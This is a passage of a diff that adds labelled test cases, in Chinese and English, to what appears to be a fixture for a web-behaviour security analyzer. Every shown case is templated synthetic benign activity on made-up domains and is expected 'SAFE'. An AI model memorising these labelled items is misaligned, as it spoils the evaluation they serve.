+    "description": "正常網站常態行為 #38",
+    "payload": {
+      "domain": "news-daily-38.org",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to /api/articles/feed",
+          "summary": "讀取新聞列表第 38 頁資料",
+          "evidence": {
+            "url": "https://news-daily-38.org/api/articles?page=38",
+            "method": "GET",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "LOW",
+          "action": "inject DOM article card",
+          "summary": "渲染了 76 個新聞文章預覽卡片",
+          "evidence": {
+            "elementSnippet": "<article class=\"news-item\">新聞標題 #38</article>"
+          },
+          "count": 2
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-039",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #39",
+    "payload": {
+      "domain": "developer-docs-39.io",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "LOW",
+          "action": "access key \"theme_mode\"",
+          "summary": "讀取與寫入使用者介面暗黑模式設定",
+          "evidence": {
+            "key": "theme_mode",
+            "stackTrace": "at setTheme (theme.js:25)"
+          },
+          "count": 2
+        },
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "input listener on search bar",
+          "summary": "在文件搜尋輸入框綁定 input 事件",
+          "evidence": {
+            "eventType": "input",
+            "targetElement": "<input type=\"search\" placeholder=\"搜尋 API...\">"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-040",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #40",
+    "payload": {
+      "domain": "forum-community-40.net",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to cdnjs.cloudflare.com",
+          "summary": "載入開源語法高亮外掛 prism.js",
+          "evidence": {
+            "url": "https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js",
+            "method": "GET",
+            "isSameOrigin": false
+          },
+          "count": 1
+        },
+        {
+          "category": "navigation",
+          "risk_level": "LOW",
+          "action": "internal redirect to /thread/42",
+          "summary": "點擊頁籤切換至討論區主題帖",
+          "evidence": {
+            "url": "https://forum-community-40.net/thread/42",
+            "isSameOrigin": true
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-041",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #41",
+    "payload": {
+      "domain": "shop-portal-41.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "click listener on button",
+          "summary": "在 <button id=\"add-to-cart-41\"> 上註冊了 click 監聽器",
+          "evidence": {
+            "eventType": "click",
+            "targetElement": "<button id=\"btn-41\">加入購物車</button>",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/cart/item-41",
+          "summary": "向 https://shop-portal-41.com/api/cart 加入商品",
+          "evidence": {
+            "url": "https://shop-portal-41.com/api/cart",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"itemId\":41,\"qty\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-042",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #42",
+    "payload": {
+      "domain": "news-daily-42.org",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to /api/articles/feed",
+          "summary": "讀取新聞列表第 42 頁資料",
+          "evidence": {
+            "url": "https://news-daily-42.org/api/articles?page=42",
+            "method": "GET",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "LOW",
+          "action": "inject DOM article card",
+          "summary": "渲染了 84 個新聞文章預覽卡片",
+          "evidence": {
+            "elementSnippet": "<article class=\"news-item\">新聞標題 #42</article>"
+          },
+          "count": 2
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-043",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #43",
+    "payload": {
+      "domain": "developer-docs-43.io",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "LOW",
+          "action": "access key \"theme_mode\"",
+          "summary": "讀取與寫入使用者介面暗黑模式設定",
+          "evidence": {
+            "key": "theme_mode",
+            "stackTrace": "at setTheme (theme.js:25)"
+          },
+          "count": 2
+        },
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "input listener on search bar",
+          "summary": "在文件搜尋輸入框綁定 input 事件",
+          "evidence": {
+            "eventType": "input",
+            "targetElement": "<input type=\"search\" placeholder=\"搜尋 API...\">"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-044",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #44",
+    "payload": {
+      "domain": "forum-community-44.net",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to cdnjs.cloudflare.com",
+          "summary": "載入開源語法高亮外掛 prism.js",
+          "evidence": {
+            "url": "https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js",
+            "method": "GET",
+            "isSameOrigin": false
+          },
+          "count": 1
+        },
+        {
+          "category": "navigation",
+          "risk_level": "LOW",
+          "action": "internal redirect to /thread/42",
+          "summary": "點擊頁籤切換至討論區主題帖",
+          "evidence": {
+            "url": "https://forum-community-44.net/thread/42",
+            "isSameOrigin": true
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-045",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #45",
+    "payload": {
+      "domain": "shop-portal-45.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "click listener on button",
+          "summary": "在 <button id=\"add-to-cart-45\"> 上註冊了 click 監聽器",
+          "evidence": {
+            "eventType": "click",
+            "targetElement": "<button id=\"btn-45\">加入購物車</button>",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/cart/item-45",
+          "summary": "向 https://shop-portal-45.com/api/cart 加入商品",
+          "evidence": {
+            "url": "https://shop-portal-45.com/api/cart",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"itemId\":45,\"qty\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-046",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #46",
+    "payload": {
+      "domain": "news-daily-46.org",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to /api/articles/feed",
+          "summary": "讀取新聞列表第 46 頁資料",
+          "evidence": {
+            "url": "https://news-daily-46.org/api/articles?page=46",
+            "method": "GET",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "LOW",
+          "action": "inject DOM article card",
+          "summary": "渲染了 92 個新聞文章預覽卡片",
+          "evidence": {
+            "elementSnippet": "<article class=\"news-item\">新聞標題 #46</article>"
+          },
+          "count": 2
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-047",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #47",
+    "payload": {
+      "domain": "developer-docs-47.io",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "LOW",
+          "action": "access key \"theme_mode\"",
+          "summary": "讀取與寫入使用者介面暗黑模式設定",
+          "evidence": {
+            "key": "theme_mode",
+            "stackTrace": "at setTheme (theme.js:25)"
+          },
+          "count": 2
+        },
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "input listener on search bar",
+          "summary": "在文件搜尋輸入框綁定 input 事件",
+          "evidence": {
+            "eventType": "input",
+            "targetElement": "<input type=\"search\" placeholder=\"搜尋 API...\">"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-048",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #48",
+    "payload": {
+      "domain": "forum-community-48.net",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to cdnjs.cloudflare.com",
+          "summary": "載入開源語法高亮外掛 prism.js",
+          "evidence": {
+            "url": "https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js",
+            "method": "GET",
+            "isSameOrigin": false
+          },
+          "count": 1
+        },
+        {
+          "category": "navigation",
+          "risk_level": "LOW",
+          "action": "internal redirect to /thread/42",
+          "summary": "點擊頁籤切換至討論區主題帖",
+          "evidence": {
+            "url": "https://forum-community-48.net/thread/42",
+            "isSameOrigin": true
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-049",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #49",
+    "payload": {
+      "domain": "shop-portal-49.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "click listener on button",
+          "summary": "在 <button id=\"add-to-cart-49\"> 上註冊了 click 監聽器",
+          "evidence": {
+            "eventType": "click",
+            "targetElement": "<button id=\"btn-49\">加入購物車</button>",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/cart/item-49",
+          "summary": "向 https://shop-portal-49.com/api/cart 加入商品",
+          "evidence": {
+            "url": "https://shop-portal-49.com/api/cart",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"itemId\":49,\"qty\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-050",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #50",
+    "payload": {
+      "domain": "news-daily-50.org",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to /api/articles/feed",
+          "summary": "讀取新聞列表第 50 頁資料",
+          "evidence": {
+            "url": "https://news-daily-50.org/api/articles?page=50",
+            "method": "GET",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "LOW",
+          "action": "inject DOM article card",
+          "summary": "渲染了 100 個新聞文章預覽卡片",
+          "evidence": {
+            "elementSnippet": "<article class=\"news-item\">新聞標題 #50</article>"
+          },
+          "count": 2
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-051",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #51",
+    "payload": {
+      "domain": "developer-docs-51.io",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "LOW",
+          "action": "access key \"theme_mode\"",
+          "summary": "讀取與寫入使用者介面暗黑模式設定",
+          "evidence": {
+            "key": "theme_mode",
+            "stackTrace": "at setTheme (theme.js:25)"
+          },
+          "count": 2
+        },
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "input listener on search bar",
+          "summary": "在文件搜尋輸入框綁定 input 事件",
+          "evidence": {
+            "eventType": "input",
+            "targetElement": "<input type=\"search\" placeholder=\"搜尋 API...\">"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-052",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #52",
+    "payload": {
+      "domain": "forum-community-52.net",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to cdnjs.cloudflare.com",
+          "summary": "載入開源語法高亮外掛 prism.js",
+          "evidence": {
+            "url": "https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js",
+            "method": "GET",
+            "isSameOrigin": false
+          },
+          "count": 1
+        },
+        {
+          "category": "navigation",
+          "risk_level": "LOW",
+          "action": "internal redirect to /thread/42",
+          "summary": "點擊頁籤切換至討論區主題帖",
+          "evidence": {
+            "url": "https://forum-community-52.net/thread/42",
+            "isSameOrigin": true
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-053",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #53",
+    "payload": {
+      "domain": "shop-portal-53.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "click listener on button",
+          "summary": "在 <button id=\"add-to-cart-53\"> 上註冊了 click 監聽器",
+          "evidence": {
+            "eventType": "click",
+            "targetElement": "<button id=\"btn-53\">加入購物車</button>",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/cart/item-53",
+          "summary": "向 https://shop-portal-53.com/api/cart 加入商品",
+          "evidence": {
+            "url": "https://shop-portal-53.com/api/cart",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"itemId\":53,\"qty\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-054",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #54",
+    "payload": {
+      "domain": "news-daily-54.org",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to /api/articles/feed",
+          "summary": "讀取新聞列表第 54 頁資料",
+          "evidence": {
+            "url": "https://news-daily-54.org/api/articles?page=54",
+            "method": "GET",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "LOW",
+          "action": "inject DOM article card",
+          "summary": "渲染了 108 個新聞文章預覽卡片",
+          "evidence": {
+            "elementSnippet": "<article class=\"news-item\">新聞標題 #54</article>"
+          },
+          "count": 2
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-055",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #55",
+    "payload": {
+      "domain": "developer-docs-55.io",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "LOW",
+          "action": "access key \"theme_mode\"",
+          "summary": "讀取與寫入使用者介面暗黑模式設定",
+          "evidence": {
+            "key": "theme_mode",
+            "stackTrace": "at setTheme (theme.js:25)"
+          },
+          "count": 2
+        },
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "input listener on search bar",
+          "summary": "在文件搜尋輸入框綁定 input 事件",
+          "evidence": {
+            "eventType": "input",
+            "targetElement": "<input type=\"search\" placeholder=\"搜尋 API...\">"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-056",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #56",
+    "payload": {
+      "domain": "forum-community-56.net",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to cdnjs.cloudflare.com",
+          "summary": "載入開源語法高亮外掛 prism.js",
+          "evidence": {
+            "url": "https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js",
+            "method": "GET",
+            "isSameOrigin": false
+          },
+          "count": 1
+        },
+        {
+          "category": "navigation",
+          "risk_level": "LOW",
+          "action": "internal redirect to /thread/42",
+          "summary": "點擊頁籤切換至討論區主題帖",
+          "evidence": {
+            "url": "https://forum-community-56.net/thread/42",
+            "isSameOrigin": true
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-057",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #57",
+    "payload": {
+      "domain": "shop-portal-57.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "click listener on button",
+          "summary": "在 <button id=\"add-to-cart-57\"> 上註冊了 click 監聽器",
+          "evidence": {
+            "eventType": "click",
+            "targetElement": "<button id=\"btn-57\">加入購物車</button>",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/cart/item-57",
+          "summary": "向 https://shop-portal-57.com/api/cart 加入商品",
+          "evidence": {
+            "url": "https://shop-portal-57.com/api/cart",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"itemId\":57,\"qty\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-058",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #58",
+    "payload": {
+      "domain": "news-daily-58.org",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to /api/articles/feed",
+          "summary": "讀取新聞列表第 58 頁資料",
+          "evidence": {
+            "url": "https://news-daily-58.org/api/articles?page=58",
+            "method": "GET",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "LOW",
+          "action": "inject DOM article card",
+          "summary": "渲染了 116 個新聞文章預覽卡片",
+          "evidence": {
+            "elementSnippet": "<article class=\"news-item\">新聞標題 #58</article>"
+          },
+          "count": 2
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-059",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #59",
+    "payload": {
+      "domain": "developer-docs-59.io",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "LOW",
+          "action": "access key \"theme_mode\"",
+          "summary": "讀取與寫入使用者介面暗黑模式設定",
+          "evidence": {
+            "key": "theme_mode",
+            "stackTrace": "at setTheme (theme.js:25)"
+          },
+          "count": 2
+        },
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "input listener on search bar",
+          "summary": "在文件搜尋輸入框綁定 input 事件",
+          "evidence": {
+            "eventType": "input",
+            "targetElement": "<input type=\"search\" placeholder=\"搜尋 API...\">"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-060",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #60",
+    "payload": {
+      "domain": "forum-community-60.net",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to cdnjs.cloudflare.com",
+          "summary": "載入開源語法高亮外掛 prism.js",
+          "evidence": {
+            "url": "https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js",
+            "method": "GET",
+            "isSameOrigin": false
+          },
+          "count": 1
+        },
+        {
+          "category": "navigation",
+          "risk_level": "LOW",
+          "action": "internal redirect to /thread/42",
+          "summary": "點擊頁籤切換至討論區主題帖",
+          "evidence": {
+            "url": "https://forum-community-60.net/thread/42",
+            "isSameOrigin": true
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-061",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #61",
+    "payload": {
+      "domain": "shop-portal-61.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "click listener on button",
+          "summary": "在 <button id=\"add-to-cart-61\"> 上註冊了 click 監聽器",
+          "evidence": {
+            "eventType": "click",
+            "targetElement": "<button id=\"btn-61\">加入購物車</button>",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/cart/item-61",
+          "summary": "向 https://shop-portal-61.com/api/cart 加入商品",
+          "evidence": {
+            "url": "https://shop-portal-61.com/api/cart",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"itemId\":61,\"qty\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-062",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #62",
+    "payload": {
+      "domain": "news-daily-62.org",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to /api/articles/feed",
+          "summary": "讀取新聞列表第 62 頁資料",
+          "evidence": {
+            "url": "https://news-daily-62.org/api/articles?page=62",
+            "method": "GET",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "LOW",
+          "action": "inject DOM article card",
+          "summary": "渲染了 124 個新聞文章預覽卡片",
+          "evidence": {
+            "elementSnippet": "<article class=\"news-item\">新聞標題 #62</article>"
+          },
+          "count": 2
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-063",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #63",
+    "payload": {
+      "domain": "developer-docs-63.io",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "LOW",
+          "action": "access key \"theme_mode\"",
+          "summary": "讀取與寫入使用者介面暗黑模式設定",
+          "evidence": {
+            "key": "theme_mode",
+            "stackTrace": "at setTheme (theme.js:25)"
+          },
+          "count": 2
+        },
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "input listener on search bar",
+          "summary": "在文件搜尋輸入框綁定 input 事件",
+          "evidence": {
+            "eventType": "input",
+            "targetElement": "<input type=\"search\" placeholder=\"搜尋 API...\">"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-064",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #64",
+    "payload": {
+      "domain": "forum-community-64.net",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to cdnjs.cloudflare.com",
+          "summary": "載入開源語法高亮外掛 prism.js",
+          "evidence": {
+            "url": "https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js",
+            "method": "GET",
+            "isSameOrigin": false
+          },
+          "count": 1
+        },
+        {
+          "category": "navigation",
+          "risk_level": "LOW",
+          "action": "internal redirect to /thread/42",
+          "summary": "點擊頁籤切換至討論區主題帖",
+          "evidence": {
+            "url": "https://forum-community-64.net/thread/42",
+            "isSameOrigin": true
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-065",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #65",
+    "payload": {
+      "domain": "shop-portal-65.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "click listener on button",
+          "summary": "在 <button id=\"add-to-cart-65\"> 上註冊了 click 監聽器",
+          "evidence": {
+            "eventType": "click",
+            "targetElement": "<button id=\"btn-65\">加入購物車</button>",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/cart/item-65",
+          "summary": "向 https://shop-portal-65.com/api/cart 加入商品",
+          "evidence": {
+            "url": "https://shop-portal-65.com/api/cart",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"itemId\":65,\"qty\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-066",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #66",
+    "payload": {
+      "domain": "news-daily-66.org",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to /api/articles/feed",
+          "summary": "讀取新聞列表第 66 頁資料",
+          "evidence": {
+            "url": "https://news-daily-66.org/api/articles?page=66",
+            "method": "GET",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "LOW",
+          "action": "inject DOM article card",
+          "summary": "渲染了 132 個新聞文章預覽卡片",
+          "evidence": {
+            "elementSnippet": "<article class=\"news-item\">新聞標題 #66</article>"
+          },
+          "count": 2
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-067",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #67",
+    "payload": {
+      "domain": "developer-docs-67.io",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "LOW",
+          "action": "access key \"theme_mode\"",
+          "summary": "讀取與寫入使用者介面暗黑模式設定",
+          "evidence": {
+            "key": "theme_mode",
+            "stackTrace": "at setTheme (theme.js:25)"
+          },
+          "count": 2
+        },
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "input listener on search bar",
+          "summary": "在文件搜尋輸入框綁定 input 事件",
+          "evidence": {
+            "eventType": "input",
+            "targetElement": "<input type=\"search\" placeholder=\"搜尋 API...\">"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-068",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #68",
+    "payload": {
+      "domain": "forum-community-68.net",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to cdnjs.cloudflare.com",
+          "summary": "載入開源語法高亮外掛 prism.js",
+          "evidence": {
+            "url": "https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js",
+            "method": "GET",
+            "isSameOrigin": false
+          },
+          "count": 1
+        },
+        {
+          "category": "navigation",
+          "risk_level": "LOW",
+          "action": "internal redirect to /thread/42",
+          "summary": "點擊頁籤切換至討論區主題帖",
+          "evidence": {
+            "url": "https://forum-community-68.net/thread/42",
+            "isSameOrigin": true
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-069",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #69",
+    "payload": {
+      "domain": "shop-portal-69.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "click listener on button",
+          "summary": "在 <button id=\"add-to-cart-69\"> 上註冊了 click 監聽器",
+          "evidence": {
+            "eventType": "click",
+            "targetElement": "<button id=\"btn-69\">加入購物車</button>",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/cart/item-69",
+          "summary": "向 https://shop-portal-69.com/api/cart 加入商品",
+          "evidence": {
+            "url": "https://shop-portal-69.com/api/cart",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"itemId\":69,\"qty\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-070",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #70",
+    "payload": {
+      "domain": "news-daily-70.org",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to /api/articles/feed",
+          "summary": "讀取新聞列表第 70 頁資料",
+          "evidence": {
+            "url": "https://news-daily-70.org/api/articles?page=70",
+            "method": "GET",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "LOW",
+          "action": "inject DOM article card",
+          "summary": "渲染了 140 個新聞文章預覽卡片",
+          "evidence": {
+            "elementSnippet": "<article class=\"news-item\">新聞標題 #70</article>"
+          },
+          "count": 2
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-071",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #71",
+    "payload": {
+      "domain": "developer-docs-71.io",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "LOW",
+          "action": "access key \"theme_mode\"",
+          "summary": "讀取與寫入使用者介面暗黑模式設定",
+          "evidence": {
+            "key": "theme_mode",
+            "stackTrace": "at setTheme (theme.js:25)"
+          },
+          "count": 2
+        },
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "input listener on search bar",
+          "summary": "在文件搜尋輸入框綁定 input 事件",
+          "evidence": {
+            "eventType": "input",
+            "targetElement": "<input type=\"search\" placeholder=\"搜尋 API...\">"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-072",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #72",
+    "payload": {
+      "domain": "forum-community-72.net",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to cdnjs.cloudflare.com",
+          "summary": "載入開源語法高亮外掛 prism.js",
+          "evidence": {
+            "url": "https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js",
+            "method": "GET",
+            "isSameOrigin": false
+          },
+          "count": 1
+        },
+        {
+          "category": "navigation",
+          "risk_level": "LOW",
+          "action": "internal redirect to /thread/42",
+          "summary": "點擊頁籤切換至討論區主題帖",
+          "evidence": {
+            "url": "https://forum-community-72.net/thread/42",
+            "isSameOrigin": true
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-073",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #73",
+    "payload": {
+      "domain": "shop-portal-73.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "click listener on button",
+          "summary": "在 <button id=\"add-to-cart-73\"> 上註冊了 click 監聽器",
+          "evidence": {
+            "eventType": "click",
+            "targetElement": "<button id=\"btn-73\">加入購物車</button>",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/cart/item-73",
+          "summary": "向 https://shop-portal-73.com/api/cart 加入商品",
+          "evidence": {
+            "url": "https://shop-portal-73.com/api/cart",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"itemId\":73,\"qty\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-074",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #74",
+    "payload": {
+      "domain": "news-daily-74.org",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to /api/articles/feed",
+          "summary": "讀取新聞列表第 74 頁資料",
+          "evidence": {
+            "url": "https://news-daily-74.org/api/articles?page=74",
+            "method": "GET",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "LOW",
+          "action": "inject DOM article card",
+          "summary": "渲染了 148 個新聞文章預覽卡片",
+          "evidence": {
+            "elementSnippet": "<article class=\"news-item\">新聞標題 #74</article>"
+          },
+          "count": 2
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-075",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #75",
+    "payload": {
+      "domain": "developer-docs-75.io",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "LOW",
+          "action": "access key \"theme_mode\"",
+          "summary": "讀取與寫入使用者介面暗黑模式設定",
